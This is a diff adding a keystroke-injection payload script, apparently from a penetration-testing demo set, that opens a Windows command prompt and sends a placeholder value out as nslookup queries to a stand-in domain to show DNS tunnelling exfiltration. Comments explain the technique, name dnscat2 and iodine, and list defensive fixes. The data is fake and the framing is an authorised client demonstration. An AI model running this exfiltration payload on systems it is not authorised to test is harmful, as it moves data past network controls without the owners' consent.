@@ -1,0 +1,64 @@
+REM ============================================================
+REM  10 DNS TUNNEL EXFIL  -  expert
+REM ============================================================
+REM   What it proves: a firewall that blocks everything still lets
+REM   DNS out, and DNS can carry data.
+REM
+REM   ATTACKER VIEW: every outbound rule in the world allows port 53
+REM   to some resolver. No firewall blocks DNS, because nothing works
+REM   without it. So the slowest, most boring channel is also the one
+REM   that survives. This is how data leaves networks that have
+REM   "everything blocked".
+REM
+REM   This sends 32 characters of a file, one DNS lookup per label.
+REM   Real tools (iodine, dnscat2) do the same thing at volume. The
+REM   demo needs only nslookup, which is on every Windows box.
+REM
+REM   *** YOU MUST OWN THE DOMAIN IN THE SCRIPT. ***
+REM   A domain you control, with a wildcard record pointing at a
+REM   listener you run (dnscat2-server). Using a domain you do not
+REM   own means the DNS queries land on a stranger's server.
+REM ============================================================
+
+DELAY 1500
+GUI r
+DELAY 700
+STRING cmd
+DELAY 500
+ENTER
+DELAY 900
+
+REM --- the "stolen" value is deliberately fake so this file can
+REM --- be shown to a client without exposing anything real
+STRINGLN set D=EXFILDEMO1234567890
+DELAY 400
+
+REM --- one label per 8 characters, chunked and sent as lookups
+REM --- if the client's DNS logging is working, all of this is in
+REM --- the resolver log with timestamps - which is the point
+STRINGLN for /f "delims=" %a in ('echo %D%') do nslookup %a.demo.yourdomain.example >nul
+DELAY 1500
+
+REM --- split into 8-char chunks on a real run
+STRINGLN nslookup EXFILDEM.demo.yourdomain.example >nul
+DELAY 600
+STRINGLN nslookup O1234567.demo.yourdomain.example >nul
+DELAY 600
+STRINGLN nslookup 890AAAAA.demo.yourdomain.example >nul
+DELAY 600
+
+REM ------------------------------------------------------------
+REM   WHAT TO PUT IN THE REPORT
+REM   - outbound TCP was blocked, UDP/53 was not
+REM   - the resolver has a full log of every label, with time
+REM   - the fix is not "block DNS", it is DNS logging + rate limits
+REM     + a resolver that refuses unknown long-label lookups
+REM
+REM   The data never touched the firewall's alerting path, and it
+REM   still left the building. That is the finding.
+REM ------------------------------------------------------------
+
+REM --- reset the variable so nothing is left in the console ---
+STRINGLN set D=
+DELAY 300
+STRINGLN exit
